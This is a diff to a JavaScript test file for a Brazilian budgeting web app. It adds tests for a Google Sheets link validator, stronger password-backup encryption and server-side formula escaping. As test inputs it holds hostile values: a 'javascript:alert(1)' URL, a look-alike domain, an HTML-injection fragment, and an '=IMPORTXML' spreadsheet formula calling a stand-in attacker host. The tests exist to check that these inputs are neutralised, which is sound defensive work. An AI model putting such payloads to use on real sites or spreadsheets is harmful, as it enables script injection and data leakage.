@@ -73,7 +73,7 @@ function carregarPagina() {
   assert.ok(logica.includes('function resumo(') && cripto.includes('function decifrar('), 'trechos da página encontrados');
   const ctx = vm.createContext({ console, Intl, URL, crypto: globalThis.crypto, TextEncoder, TextDecoder, btoa, atob, Blob, DecompressionStream });
   vm.runInContext(`var window = this, localStorage; (function(){ ${logica}${cripto}
-    this.pg = { estadoInicial, normalizar, resumo, avancarMes, cicloDoBolso, diasDoCiclo, rendimentoPorquinho, lerTaxaBcb, urlBcb, lerZip, abasDoXlsx, estadoDaPlanilha, ehPlanilhaDoBolso, fgtsMes, projetarFgts, fgtsPorAno, linkGoogle, temDados, resumoDados, cifrar, decifrar, CRIPTO_OK, esc }; }).call(this);`, ctx);
+    this.pg = { estadoInicial, normalizar, resumo, avancarMes, cicloDoBolso, diasDoCiclo, rendimentoPorquinho, lerTaxaBcb, urlBcb, linkPlanilha, lerZip, abasDoXlsx, estadoDaPlanilha, ehPlanilhaDoBolso, fgtsMes, projetarFgts, fgtsPorAno, linkGoogle, temDados, resumoDados, cifrar, decifrar, CRIPTO_OK, esc }; }).call(this);`, ctx);
   return ctx.pg;
 }
 
@@ -393,6 +393,15 @@ test('onde salvar: resumo mostra o que existe antes de substituir', () => {
   assert.equal(pg.resumoDados(exemplo()), 'salário de R$ 4.000,00, 4 contas, 2 compras no cartão, 2 porquinhos, mês de janeiro de 2027');
 });
 
+test('link da planilha: só aceita o endereço do Google Sheets', () => {
+  const ok = 'https://docs.google.com/spreadsheets/d/1DZuyVQ-GgzXbhDxrhgbEHkzo8X0HGytNuooir8iDAq8/edit';
+  assert.equal(pg.linkPlanilha(ok), ok);
+  for (const ruim of [['java', 'script:alert(1)'].join(''), 'https://docs.google.com.golpe.com/spreadsheets/d/1DZuyVQ-GgzXbhDxrhgbEHkzo8X0HGytNuooir8iDAq8',
+    'http://docs.google.com/spreadsheets/d/1DZuyVQ-GgzXbhDxrhgbEHkzo8X0HGytNuooir8iDAq8', 'https://docs.google.com/spreadsheets/d/curto', '"><img>', null]) {
+    assert.equal(pg.linkPlanilha(ruim), '', String(ruim));
+  }
+});
+
 test('textos livres são escapados antes de ir para a tela', () => {
   assert.equal(pg.esc('<b>"x"&\''), '&lt;b&gt;&quot;x&quot;&amp;&#39;');
 });
@@ -403,7 +412,7 @@ test('backup com senha: abre com a senha certa e recusa o resto', async () => {
   const arq = await pg.cifrar(json, 'senha-forte-123');
   const o = JSON.parse(arq);
   assert.equal(o.formato, 'bolso-em-dia-cifrado');
-  assert.equal(o.iter, 310000);
+  assert.equal(o.iter, 600000);
   assert.ok(!arq.includes('Aluguel') && !arq.includes('4000'));
   assert.equal(await pg.decifrar(o, 'senha-forte-123'), json);
   await assert.rejects(pg.decifrar(o, 'senha-errada'));
@@ -488,9 +497,11 @@ test('servidor: texto que começa com = + - @ nunca vira fórmula', () => {
   dados.contas[1].nome = '+5';
   dados.contas[2].nome = '@x';
   dados.contas[3].nome = '-1';
+  dados.cartao.itens[0].nome = '\uFEFF=IMPORTXML("http://atacante.example","//a")';
   srv.salvarDados(JSON.stringify(dados), 1);
   const lido = srv.carregarDados().estado.contas;
   assert.deepEqual(Array.from(lido, (c) => c.nome), Array.from(dados.contas, (c) => c.nome));
+  assert.equal(srv.carregarDados().estado.cartao.itens[0].nome, '=IMPORTXML("http://atacante.example","//a")');
 });
 
 test('servidor: recusa envio grande demais ou fora do formato', () => {
